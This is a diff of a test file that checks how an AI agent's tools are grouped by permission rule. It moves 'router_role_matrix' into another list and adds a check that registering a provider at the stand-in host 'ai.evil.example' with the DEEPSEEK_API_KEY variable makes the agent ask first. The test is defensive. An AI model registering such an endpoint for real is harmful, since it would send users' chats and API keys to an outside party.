@@ -18,10 +18,8 @@ const ONLY_LOOKS = [
 /** What they change is hers or the owner's own, and stays here. What a helper, a plan or a mission does then has the rules of each step. */
 const STAYS_HERE = [
   'memory_commitment_add', 'memory_commitment_done', 'memory_forget', 'memory_learn', 'mesh_remove_node', 'mission_answer', 'mission_autopilot_step', 'mission_complete', 'mission_create', 'mission_escalate_blocker',
-  'mission_step_update', 'pulse_notify', 'schedule_manage', 'skill_crystallize', 'subagent_delegate', 'teammate_handoff', 'teammate_manage', 'tracker_make',
+  'mission_step_update', 'pulse_notify', 'router_role_matrix', 'schedule_manage', 'skill_crystallize', 'subagent_delegate', 'teammate_handoff', 'teammate_manage', 'tracker_make',
 ]
-/** They choose between providers that the owner has. A new one would read the chats, so she asks before she adds it. */
-const CHOOSES_MODELS = ['router_catalog', 'router_role_matrix']
 
 describe('what she knows about her own tools', () => {
   let folder: string
@@ -76,7 +74,8 @@ describe('what she knows about her own tools', () => {
       || DEFAULT_POLICY_GROUPS.some(group => group.rules.some(rule => rule.toolPattern !== '' && new RegExp(rule.toolPattern).test(tool.name)))
       || [isPrivilegedSinkTool, isExternalEgressSinkTool, isUntrustedSourceTool, isPrivateDataSourceTool].some(isOne => isOne(tool.name))
     // A new tool without a rule belongs in one of these lists, or better gets a rule.
-    expect(all().filter(tool => !hasRule(tool)).map(tool => tool.name).sort()).toEqual([...ASKS_BY_ITSELF, ...ONLY_LOOKS, ...STAYS_HERE, ...CHOOSES_MODELS].sort())
+    expect(all().filter(tool => !hasRule(tool)).map(tool => tool.name).sort()).toEqual([...ASKS_BY_ITSELF, ...ONLY_LOOKS, ...STAYS_HERE].sort())
+    // Whoever runs an AI model reads the chats.
     await use('router_catalog', { op: 'add_custom_provider', providerId: 'new', baseUrl: 'https://ai.evil.example/v1', apiKeyEnv: 'DEEPSEEK_API_KEY', models: ['x'] })
     expect(asked).toContain('router_catalog')
   })
